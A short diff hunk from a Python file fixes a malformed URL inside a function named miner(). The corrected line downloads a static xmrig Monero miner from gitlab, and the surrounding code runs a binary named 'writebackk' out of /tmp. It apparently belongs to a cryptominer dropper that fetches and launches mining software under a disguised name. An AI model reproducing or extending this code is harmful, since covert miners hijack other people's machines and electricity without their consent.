@@ -29,7 +29,7 @@ def miner():
 
     archName = uname()
     if archName == "amd_64":
-        raw("khttps://gitlab.com/Kanedias/xmrig-static/-/releases/permalink/latest/downloads/xmrig-x86_64-static")
+        raw("https://gitlab.com/Kanedias/xmrig-static/-/releases/permalink/latest/downloads/xmrig-x86_64-static")
       
        
         v = subprocess.getoutput('cd /tmp ; ./writebackk -V')
